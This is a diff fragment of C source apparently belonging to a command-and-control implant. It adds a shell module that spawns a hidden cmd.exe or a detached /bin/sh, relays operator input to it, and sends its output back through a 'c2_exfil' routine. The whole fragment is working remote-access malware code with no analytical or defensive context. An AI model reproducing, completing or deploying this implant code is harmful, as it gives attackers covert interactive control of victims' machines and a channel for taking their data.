+    /* Non-blocking read of stdout */
+    DWORD _avail = 0;
+    if (PeekNamedPipe(g_mux_stdout_r, NULL, 0, NULL, &_avail, NULL) && _avail > 0) {
+        char _obuf[4096];
+        DWORD _n = _avail < sizeof(_obuf) ? _avail : (DWORD)sizeof(_obuf);
+        DWORD _rn = 0;
+        if (ReadFile(g_mux_stdout_r, _obuf, _n, &_rn, NULL) && _rn > 0) {
+            c2_exfil("SHELL_OUTPUT", _obuf, (int)_rn);
+        }
+    }
+    /* Write pending input to stdin */
+    if (g_mux_input_mtx) WaitForSingleObject(g_mux_input_mtx, INFINITE);
+    if (g_mux_input_len > 0 && g_mux_stdin_w != INVALID_HANDLE_VALUE) {
+        DWORD _wn = 0;
+        WriteFile(g_mux_stdin_w, g_mux_input_buf, g_mux_input_len, &_wn, NULL);
+        g_mux_input_len = 0;
+    }
+    if (g_mux_input_mtx) ReleaseMutex(g_mux_input_mtx);
+#else
+    if (!g_mux_active || g_mux_stdout_r < 0) return 0;
+    /* Check if child exited */
+    int _wst = 0;
+    if (waitpid(g_mux_proc, &_wst, WNOHANG) > 0) {
+        g_mux_active = 0;
+        close(g_mux_stdout_r); g_mux_stdout_r = -1;
+        close(g_mux_stdin_w);  g_mux_stdin_w  = -1;
+        g_mux_proc = -1;
+        return 0;
+    }
+    /* Non-blocking read */
+    {
+        char _obuf[4096];
+        int _rn = (int)read(g_mux_stdout_r, _obuf, sizeof(_obuf));
+        if (_rn > 0) c2_exfil("SHELL_OUTPUT", _obuf, _rn);
+    }
+    /* Write pending input */
+    pthread_mutex_lock(&g_mux_input_mtx);
+    if (g_mux_input_len > 0 && g_mux_stdin_w >= 0) {
+        write(g_mux_stdin_w, g_mux_input_buf, g_mux_input_len);
+        g_mux_input_len = 0;
+    }
+    pthread_mutex_unlock(&g_mux_input_mtx);
+#endif
+    return 0;
+#endif
+}
+
+#ifdef _WIN32
+int mod_shell_trigger(const char *host, int port) {
+#ifdef HTTP_TRANSPORT
+    (void)host; (void)port;
+    return 0;
+#else
+    (void)host; (void)port;
+    if (g_mux_active) return 0;
+    SECURITY_ATTRIBUTES _sa = { sizeof(_sa), NULL, TRUE };
+    HANDLE _hStdinR, _hStdoutW;
+    if (!CreatePipe(&_hStdinR, &g_mux_stdin_w, &_sa, 0)) return -1;
+    if (!CreatePipe(&g_mux_stdout_r, &_hStdoutW, &_sa, 0)) {
+        CloseHandle(_hStdinR); CloseHandle(g_mux_stdin_w);
+        g_mux_stdin_w = INVALID_HANDLE_VALUE; return -1;
+    }
+    SetHandleInformation(g_mux_stdin_w,  HANDLE_FLAG_INHERIT, 0);
+    SetHandleInformation(g_mux_stdout_r, HANDLE_FLAG_INHERIT, 0);
+    proc_opts _po = PROC_OPTS_DEFAULT;
+    _po.hidden = TRUE;
+    _po.inherit_handles = TRUE;
+    _po.stdin_h  = _hStdinR;
+    _po.stdout_h = _hStdoutW;
+    _po.stderr_h = _hStdoutW;
+    proc_result _pr;
+    if (proc_create(NULL, "cmd.exe", NULL, &_po, &_pr) != 0) {
+        CloseHandle(_hStdinR); CloseHandle(g_mux_stdin_w);
+        CloseHandle(g_mux_stdout_r); CloseHandle(_hStdoutW);
+        g_mux_stdin_w = INVALID_HANDLE_VALUE;
+        g_mux_stdout_r = INVALID_HANDLE_VALUE;
+        return -1;
+    }
+    CloseHandle(_hStdinR);
+    CloseHandle(_hStdoutW);
+    g_mux_proc = _pr.hProcess;
+    CloseHandle(_pr.hThread);
+    g_mux_active = 1;
+    return 0;
+#endif
+}
+#else
+int mod_shell_trigger(const char *host, int port) {
+#ifdef HTTP_TRANSPORT
+    (void)host; (void)port;
+    return 0;
+#else
+    (void)host; (void)port;
+    if (g_mux_active) return 0;
+    int _stdin_pipe[2], _stdout_pipe[2];
+    if (pipe(_stdin_pipe) < 0) return -1;
+    if (pipe(_stdout_pipe) < 0) { close(_stdin_pipe[0]); close(_stdin_pipe[1]); return -1; }
+    /* Set stdout read end non-blocking */
+    { int _fl = fcntl(_stdout_pipe[0], F_GETFL, 0); fcntl(_stdout_pipe[0], F_SETFL, _fl | O_NONBLOCK); }
+    pid_t _child = fork();
+    if (_child == 0) {
+        close(_stdin_pipe[1]);
+        close(_stdout_pipe[0]);
+        dup2(_stdin_pipe[0],  STDIN_FILENO);
+        dup2(_stdout_pipe[1], STDOUT_FILENO);
+        dup2(_stdout_pipe[1], STDERR_FILENO);
+        close(_stdin_pipe[0]);
+        close(_stdout_pipe[1]);
+        setsid();
+        execl("/bin/sh", "sh", NULL);
+        _exit(1);
+    }
+    close(_stdin_pipe[0]);
+    close(_stdout_pipe[1]);
+    g_mux_proc     = (int)_child;
+    g_mux_stdin_w  = _stdin_pipe[1];
+    g_mux_stdout_r = _stdout_pipe[0];
+    g_mux_active   = 1;
+    return 0;
+#endif
+}
+#endif
